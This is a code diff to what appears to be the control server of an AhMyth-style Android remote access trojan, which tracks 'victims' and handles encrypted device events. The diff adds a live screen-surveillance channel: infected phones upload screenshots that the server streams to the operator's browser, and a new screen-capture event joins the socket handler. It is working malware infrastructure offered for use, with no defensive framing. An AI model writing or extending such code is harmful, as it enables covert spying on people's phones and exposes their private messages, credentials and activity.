@@ -74,6 +74,40 @@ app.get('/api/track/:id', (req, res) => {
     res.json(v.tracks);
 });
 
+// ---------------- live screen (MJPEG) ----------------
+// the phone POSTs raw JPEG frames here; browsers subscribe to the stream below.
+const screenFrames = {}; // id -> { buf, ts, ws? }
+
+app.post('/api/screen/:id', express.raw({ type: () => true, limit: '2mb' }), (req, res) => {
+    screenFrames[req.params.id] = { buf: req.body, ts: Date.now() };
+    res.sendStatus(200);
+});
+
+app.get('/api/screen/:id/stream', (req, res) => {
+    const id = req.params.id;
+    res.writeHead(200, {
+        'Content-Type': 'multipart/x-mixed-replace; boundary=ahmythframe',
+        'Cache-Control': 'no-cache',
+        'Connection': 'keep-alive'
+    });
+    let lastTs = 0;
+    const timer = setInterval(() => {
+        const f = screenFrames[id];
+        if (f && f.ts !== lastTs) {
+            lastTs = f.ts;
+            res.write(`--ahmythframe\r\nContent-Type: image/jpeg\r\nContent-Length: ${f.buf.length}\r\n\r\n`);
+            res.write(f.buf);
+            res.write('\r\n');
+        }
+    }, 120);
+    req.on('close', () => clearInterval(timer));
+});
+
+app.get('/api/screen/:id/status', (req, res) => {
+    const f = screenFrames[req.params.id];
+    res.json({ hasFrame: !!f, age: f ? Date.now() - f.ts : null });
+});
+
 app.get('/api/victims', (req, res) => res.json(Object.values(victims).map(victimPublic)));
 
 // ---------------- socket.io ----------------
@@ -136,7 +170,7 @@ io.on('connection', (socket) => {
     // responses from the client are encrypted strings on named events
     const EVENTS = ['x0000ca', 'x0000fm', 'x0000sm', 'x0000cl', 'x0000cn',
                     'x0000mc', 'x0000lm', 'x0000nt', 'x0000ap', 'x0000wf',
-                    'x0000sh', 'x0000lt'];
+                    'x0000sh', 'x0000lt', 'x0000sc'];
 
     EVENTS.forEach(ev => {
         socket.on(ev, (payload) => {
